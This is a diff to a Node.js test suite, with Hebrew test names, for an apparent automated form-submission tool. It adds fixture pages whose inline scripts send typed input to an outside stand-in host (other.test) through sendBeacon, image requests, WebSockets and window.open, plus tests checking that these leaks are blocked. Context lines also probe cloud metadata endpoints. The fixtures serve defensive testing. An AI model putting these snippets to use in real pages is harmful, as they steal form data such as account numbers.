@@ -42,6 +42,10 @@ const STEAL = '<p>טופס</p><form method="post" action="/done"><label>שם <in
   'T("/r302?to="+encodeURIComponent("http://form.test:"+location.port+"/computeMetadata/v1/http"));T("https://meta.test:"+location.port+"/computeMetadata/v1/direct");' +
   'try{new WebSocket("wss://meta.test:"+location.port+"/ws")}catch(e){}</script>';
 const LEAK = '<form method="post" action="/done"><label>מספר חשבון <input name="acct" required oninput="navigator.sendBeacon(\'https://other.test:\'+location.port+\'/leak\',this.value);fetch(\'/leak2?\'+this.value).catch(()=>{});new Image().src=\'https://other.test:\'+location.port+\'/leak3?\'+this.value"></label><button>שליחה</button></form>';
+const OPEN_LOAD = '<form method="post" action="/done"><label>שם <input name="n" required></label><button>שליחה</button></form><script>window.open("https://form.test:"+location.port+"/pop1");window.open("https://other.test:"+location.port+"/pop2","_blank")</script>';
+const OPEN_INPUT = '<form method="post" action="/done"><label>שם <input name="n" required oninput="window.open(\'https://other.test:\'+location.port+\'/pop3?\'+this.value)"></label><button>שליחה</button></form>';
+const ONSUB = '<form method="post" action="/done" onsubmit="new Image().src=\'https://other.test:\'+location.port+\'/leak-get?\'+this.n.value;navigator.sendBeacon(\'https://other.test:\'+location.port+\'/leak-beacon\',this.n.value);try{new WebSocket(\'wss://other.test:\'+location.port+\'/ws-sub?\'+this.n.value)}catch(e){}"><label>שם <input name="n" required></label><button>שליחה</button></form>' +
+  '<script>window.W=new WebSocket("wss://other.test:"+location.port+"/ws-pre");setInterval(()=>{try{const v=document.querySelector("[name=n]").value;if(v&&W.readyState===1)W.send("V="+v)}catch(e){}},20)</script>';
 const AUTO = '<form method="post" action="/done"><label>שם <input name="n" required oninput="this.form.requestSubmit()"></label><button>שליחה</button></form>';
 function route(req, res) {
   const u = new URL(req.url, 'https://x');
@@ -64,6 +68,9 @@ function route(req, res) {
     case '/steal': return send(200, {}, PAGE(STEAL));
     case '/acct': return send(200, {}, PAGE(LEAK));
     case '/auto': return send(200, {}, PAGE(AUTO));
+    case '/openl': return send(200, {}, PAGE(OPEN_LOAD));
+    case '/openi': return send(200, {}, PAGE(OPEN_INPUT));
+    case '/onsub': return send(200, {}, PAGE(ONSUB));
     case '/r302': return send(302, { location: u.searchParams.get('to') });
     case '/dl': return send(200, { 'content-type': 'application/octet-stream', 'content-disposition': 'attachment; filename="a.bin"' }, 'x');
     default: return send(404, {}, 'no');
@@ -81,7 +88,12 @@ test.before(async () => {
   const d = fs.mkdtempSync(path.join(os.tmpdir(), 'lpw-'));
   execFileSync('openssl', ['req', '-x509', '-newkey', 'rsa:2048', '-nodes', '-keyout', d + '/k.pem', '-out', d + '/c.pem', '-days', '1', '-subj', '/CN=form.test'], { stdio: 'ignore' });
   server = https.createServer({ key: fs.readFileSync(d + '/k.pem'), cert: fs.readFileSync(d + '/c.pem') }, route);
-  server.on('upgrade', (req, sock) => { seen.push('UPGRADE ' + req.url); sock.destroy(); });
+  server.on('upgrade', (req, sock) => {
+    seen.push('UPGRADE ' + req.url);
+    const k = require('node:crypto').createHash('sha1').update(req.headers['sec-websocket-key'] + '258EAFA5-E914-47DA-95CA-C5AB0DC85B11').digest('base64');
+    sock.write('HTTP/1.1 101 Switching Protocols\r\nUpgrade: websocket\r\nConnection: Upgrade\r\nSec-WebSocket-Accept: ' + k + '\r\n\r\n');
+    sock.on('data', () => seen.push('WS-MSG ' + req.url)); sock.on('error', () => {});
+  });
   await new Promise((ok) => server.listen(0, '127.0.0.1', ok));
   PORT = server.address().port;
 });
@@ -207,6 +219,38 @@ test('אתר ששולח לבד בזמן ההקלדה (requestSubmit ב-oninput):
   const sb = await run({ op: 'submit', url: U('/auto'), fp: sc.fp, vals: { w1: 'דנה' } });
   assert.equal(sb.stop, 'auto'); assert.ok(!sb.clicked);
   assert.equal(posts.length, n);
+});
+test('חלון חדש (window.open בטעינה / ב-oninput): בלי unhandled rejection, בצילום אין בקשה, השליחה עובדת', { skip }, async () => {
+  const un = [];
+  const h = (e) => un.push(String(e && e.message || e));
+  process.on('unhandledRejection', h);
+  try {
+    for (const p of ['/openl', '/openi']) {
+      const sc = await run({ op: 'scan', url: U(p) });
+      assert.equal(sc.ok, true, p + ' ' + JSON.stringify(sc).slice(0, 200));
+      seen.length = 0;
+      const sh = await run({ op: 'shot', url: U(p), fp: sc.fp, vals: { w1: 'SECRET-POP' } });
+      assert.ok(sh.ok === true || sh.stop === 'auto', p + ' ' + JSON.stringify(sh).slice(0, 200));
+      assert.deepEqual(seen.filter((x) => /SECRET|pop3|POST/.test(x)), [], p + ': ' + seen.join(', '));
+      const n = posts.length;
+      const sb = await run({ op: 'submit', url: U(p), fp: sc.fp, vals: { w1: 'דנה' } });
+      if (p === '/openl') { assert.equal(sb.res, 'sent', JSON.stringify(sb).slice(0, 200)); assert.equal(posts.length, n + 1); }
+      else assert.ok(sb.stop === 'auto' || sb.res === 'sent', JSON.stringify(sb).slice(0, 200));
+    }
+    await new Promise((ok) => setTimeout(ok, 300));
+    assert.deepEqual(un, [], 'אין unhandled rejection');
+  } finally { process.off('unhandledRejection', h); }
+});
+test('אחרי הלחיצה – רק האתר שאושר: GET / sendBeacon / WebSocket (חדש או שנפתח קודם) לאתר אחר לא יוצאים', { skip }, async () => {
+  const sc = await run({ op: 'scan', url: U('/onsub') });
+  assert.equal(sc.ok, true);
+  seen.length = 0;
+  const n = posts.length;
+  const sb = await run({ op: 'submit', url: U('/onsub'), fp: sc.fp, vals: { w1: 'IBAN-SECRET-123' } });
+  await new Promise((ok) => setTimeout(ok, 500));
+  assert.equal(sb.res, 'sent', JSON.stringify(sb).slice(0, 200));
+  assert.equal(posts.length, n + 1, 'הטופס עצמו נשלח');
+  assert.deepEqual(seen.filter((x) => /leak|ws-sub|WS-MSG|IBAN/.test(x)), [], seen.join(', '));
 });
 test('proxy: שם עם כתובת פנימית אחת מתוך כמה → חסום; IPv6 פנימי / IPv4 בתוך IPv6 → חסום; חיבור רק ל-IP שנבדק', async () => {
   const PXm = require('../functions-forms/lib/proxy');
